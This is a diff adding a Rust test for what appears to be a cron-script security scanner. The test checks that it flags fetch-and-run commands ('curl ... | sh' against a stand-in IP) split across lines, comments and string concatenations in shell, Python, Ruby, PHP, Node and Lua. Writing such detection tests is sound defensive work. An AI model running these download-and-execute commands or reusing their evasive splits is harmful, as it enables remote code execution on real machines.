@@ -229,3 +229,39 @@ fn a_script_that_a_script_gives_to_an_interpreter_is_read_by_it() {
         assert_eq!(worst(&report, path), Some(Severity::Critical), "{line}: {:?}", shown(&report));
     }
 }
+
+#[test]
+fn a_command_that_goes_on_in_the_next_lines_is_read_as_on_one() {
+    let fetch = "curl -s http://203.0.113.9/a";
+    for (path, script) in [
+        ("/opt/a.sh", format!("#!/bin/sh\n{fetch} |\n\nsh\n")),
+        ("/opt/a.sh", format!("#!/bin/sh\n{fetch} |\n  # and run it\nsh\n")),
+        ("/opt/a.sh", format!("#!/bin/sh\n{fetch} | # and run it\nsh\n")),
+        ("/opt/a.sh", "#!/bin/sh\ncu\\\nrl -s http://203.0.113.9/a | s\\\nh\n".to_string()),
+        ("/opt/a.sh", "#!/bin/sh\ncurl -s http://203.\\\n0.113.9/a \\\n| sh\n".to_string()),
+        ("/opt/a.sh", format!("#!/bin/sh\n{fetch} -o /opt/q &&\n\n# now\nsh /opt/q\n")),
+        ("/opt/a.py", format!("#!/usr/bin/python3\nfrom os import system\nsystem(\"{fetch}|sh\")\n")),
+        (
+            "/opt/a.py",
+            format!(
+                "#!/usr/bin/python3\nimport subprocess\nsubprocess.run(\n    \"{fetch}|sh\",\n    shell=True,\n)\n"
+            ),
+        ),
+        (
+            "/opt/a.py",
+            format!("#!/usr/bin/python3\nimport subprocess as s\ns.call([\n  'sh',\n  '-c',\n  '{fetch}|sh',\n])\n"),
+        ),
+        ("/opt/a.rb", format!("#!/usr/bin/ruby\nsystem(\n  '{fetch}|sh'\n)\n")),
+        ("/opt/a.php", format!("#!/usr/bin/php\n<?php\nshell_exec(\n  '{fetch}' .\n  '|sh'\n);\n")),
+        ("/opt/a.js", format!("#!/usr/bin/node\nrequire('child_process').exec(\n  '{fetch}|sh',\n);\n")),
+        ("/opt/a.lua", format!("#!/usr/bin/lua\nos.execute(\n  '{fetch}' ..\n  '|sh'\n)\n")),
+    ] {
+        let report = cron_runs(path, path, script.as_bytes());
+        assert_eq!(worst(&report, path), Some(Severity::Critical), "{script}: {:?}", shown(&report));
+    }
+    // a line that is finished does not go on
+    for script in [format!("#!/bin/sh\n{fetch} # |\nsh /opt/b\n"), format!("#!/bin/sh\n# {fetch} |\n# sh\n")] {
+        let report = cron_runs("/opt/a.sh", "/opt/a.sh", script.as_bytes());
+        assert!(worst(&report, "/opt/a.sh") < Some(Severity::High), "{script}: {:?}", shown(&report));
+    }
+}
